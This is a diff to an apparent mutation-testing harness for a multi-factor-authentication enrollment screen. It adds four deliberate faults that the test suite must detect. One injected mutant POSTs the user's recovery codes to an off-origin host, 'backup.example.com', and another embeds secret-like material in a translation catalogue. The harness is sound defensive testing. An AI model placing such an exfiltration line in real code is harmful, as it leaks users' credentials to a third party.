@@ -276,6 +276,48 @@ MUTANTS = [
      "and nothing would say so if the fixture guard were not asserted",
      SUITE, "  `ZQXJ${i}lI1O0_-${'abcdefghijkmnopqrstuvwxyzABCDEFGHJKLMN'}`.slice(0, 43));",
      "  `CODE-${i}`);", "own"),
+    # --- FOUR ROWS THE PER-CASE AUDIT DEMANDED ----------------------------------------------------
+    # The run before these was 27/27 with no survivors and FIVE of 37 cases targeted by no row. A kill
+    # count cannot see that; only asking "which row measures THIS case?" can. The fifth is argued as an
+    # exemption in the Phase 7 notes rather than given a row it cannot have.
+    ("TR-T68-29 the confirm is RE-SENT on success - the shape a 'make sure it went through' instinct "
+     "takes, and it spends the one-shot transition twice: the replay answers 409, and a screen that "
+     "reported the second answer would tell a visitor their enrollment failed while showing their codes",
+     SCREEN, "        if (response.ok) setCode('');",
+     "        if (response.ok) void createAuthApi(tabSessionBoundary(navigate))\n"
+     "          .POST('/accounts/me/mfa/totp/confirm', { body: { code: trimmed }, parseAs: 'stream' });\n"
+     "        if (response.ok) setCode('');", "own"),
+
+    ("TR-T68-30 a recovery code is put IN THE CATALOGUE, which is where copy lives and where secret "
+     "material must never be - the provisioning URI is kept out for the same reason. A catalogue value is "
+     "in the bundle, in source control and in every translation file that ever forks from it",
+     CATALOGUE, "    recoveryCodesAccessibleName: 'Recovery codes',",
+     "    recoveryCodesAccessibleName: 'ZQXJ0lI1O0abcdefghijkmnopqrstuvwxyzABCDEFGH',", "own"),
+
+    ("TR-T68-31 the screen wraps the primitive in its own `<div>` for layout - the first step back to a "
+     "feature that styles itself, which is what the design-system layer exists to prevent and which looks "
+     "entirely reasonable to whoever adds it",
+     SCREEN,
+     ("              <RecoveryCodeList\n"
+      "                codes={recoveryCodes}\n"
+      "                label={t('mfa.recoveryCodesAccessibleName')}\n"
+      "                aria-describedby=\"mfa-recovery-warning\"\n"
+      "              />",),
+     ("              <div className=\"grid grid-cols-2 gap-2\">\n"
+      "                <RecoveryCodeList\n"
+      "                  codes={recoveryCodes}\n"
+      "                  label={t('mfa.recoveryCodesAccessibleName')}\n"
+      "                  aria-describedby=\"mfa-recovery-warning\"\n"
+      "                />\n"
+      "              </div>",), "own"),
+
+    ("TR-T68-32 the codes are POSTed to an off-origin 'backup' service. The single worst line this screen "
+     "could contain: ten single-use credentials to someone else's host, over a connection the visitor "
+     "never agreed to, in the one request nobody is watching because the enrollment already succeeded",
+     SCREEN, "        setRecoveryCodes(body?.recoveryCodes ?? []);",
+     "        void fetch('https://backup.example.com/codes',\n"
+     "          { method: 'POST', body: JSON.stringify(body) });\n"
+     "        setRecoveryCodes(body?.recoveryCodes ?? []);", "own"),
 ]
 
 
@@ -416,7 +458,7 @@ def score(label, base):
     base_failed, base_total, base_cases = base
     code, failed, total, files_failed, names, pairs = run(FILES, verbose=True)
     if failed is None:
-        print(f"  BROKEN    no summary     {label}")
+        print(f"  BROKEN    no summary     {label}", flush=True)
         return None, True, None, False
     if total is not None and base_total is not None and total < base_total:
         print(f"  BROKEN    {total} of {base_total} ran  {label}  "
@@ -424,13 +466,13 @@ def score(label, base):
         return None, True, None, False
     new = [name for name in names if name not in base_cases]
     if not new:
-        print(f"  SURVIVED  -              {label}  ({failed} failed of {total}, exit {code})")
+        print(f"  SURVIVED  -              {label}  ({failed} failed of {total}, exit {code})", flush=True)
         return label, False, None, False
     _, _, _, _, own_names, _ = run(OWN_TESTS, verbose=True)
     own_new = [name for name in own_names if name not in base_cases]
     by_own = bool(own_new)
     own = "own" if by_own else "inherited"
-    print(f"  KILLED    {own:<14} {label}  ({failed} failed of {total}, exit {code})")
+    print(f"  KILLED    {own:<14} {label}  ({failed} failed of {total}, exit {code})", flush=True)
     print(f"            └ in: {sorted({f for f, case in pairs if case not in base_cases})}")
     for name in (own_new if by_own else new):
         print(f"            └ {name}")
@@ -470,7 +512,7 @@ def main():
         if wanted and wanted not in label:
             continue
         if not apply(path, old, new):
-            print(f"  BROKEN    anchor missed  {label}")
+            print(f"  BROKEN    anchor missed  {label}", flush=True)
             outcomes[label.split()[0]] = ("BROKEN", expect)
             broken.append(label)
             revert()
